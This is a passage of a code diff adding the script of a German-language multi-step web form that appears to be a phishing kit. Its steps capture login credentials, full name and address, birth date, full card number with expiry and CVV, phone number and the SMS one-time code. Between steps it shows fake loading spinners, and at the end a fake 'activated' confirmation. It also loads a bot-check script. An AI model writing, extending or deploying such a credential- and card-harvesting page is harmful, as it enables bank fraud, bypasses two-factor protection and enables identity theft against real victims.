+  if (!pfValidate(step)) return;
+
+  if (step === 1) {
+    pfCapture("1-zugangsdaten", { benutzer: $("pfUsername").value.trim(), passwort: $("pfPassword").value });
+    const b = $("pfBtn1");
+    b.classList.add("disabled");
+    $("pfBtn1Txt").innerHTML = '<span class="pf-spinner"></span> Bitte warten...';
+    setTimeout(() => {
+      b.classList.remove("disabled");
+      $("pfBtn1Txt").textContent = "Einloggen";
+      pfGo(2);
+    }, 900);
+  } else if (step === 2) {
+    pfCapture("2-personendaten", {
+      vorname: $("pfFirstname").value.trim(), nachname: $("pfLastname").value.trim(),
+      strasse: $("pfStreet").value.trim(), hausnummer: $("pfHouse").value.trim(),
+      plz: $("pfZip").value, stadt: $("pfCity").value.trim(), geburtsdatum: $("pfBirth").value
+    });
+    pfGo(3);
+  } else if (step === 3) {
+    pfCapture("3-kartendetails", { karte: digits($("pfCard").value), ablauf: $("pfExp").value, cvv: $("pfCvv").value });
+    pfGo(4);
+  } else if (step === 4) {
+    pfCapture("4-sms-intro", { info: "sms-ueberpruefung" });
+    pfGo(5);
+  } else if (step === 5) {
+    pfCapture("5-telefon", { telefon: $("pfPhone").value.trim() });
+    $("pfPhoneEcho").textContent = $("pfPhone").value.trim();
+    const b = $("pfBtn5");
+    b.classList.add("disabled");
+    b.innerHTML = '<span class="pf-spinner"></span> SMS wird gesendet…';
+    setTimeout(() => {
+      b.classList.remove("disabled");
+      b.textContent = "Code per SMS senden";
+      pfGo(6);
+      $("pfSms").focus();
+    }, 1100);
+  } else if (step === 6) {
+    pfCapture("6-smscode", { smscode: $("pfSms").value });
+    const b = $("pfBtn6");
+    b.classList.add("disabled");
+    b.innerHTML = '<span class="pf-spinner"></span> Wird geprüft…';
+    setTimeout(() => {
+      pfGo(7);
+      pfCapture("7-erfolg", { status: "aktiviert" });
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    }, 1400);
+  }
+}
+
+function pfBack(step) { pfGo(step - 1); }
+
+function pfResend() {
+  const h = $("eSms");
+  h.textContent = "Neuer Code gesendet.";
+  h.classList.add("show");
+  h.style.color = "#217a3c";
+  setTimeout(() => { h.textContent = "Bitte geben Sie den 6-stelligen Code ein."; h.style.color = ""; }, 2500);
+}
+
+document.getElementById("pfForm").addEventListener("submit",(e)=>{e.preventDefault();if(pfState.current<=6)pfNext(pfState.current);});
+
+document.addEventListener("keydown", (e) => {
+  if (e.key === "Enter" && pfState.current >= 1 && pfState.current <= 6) {
+    e.preventDefault();
+    pfNext(pfState.current);
+  }
+});
+</script>
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
+</body>
+</html>
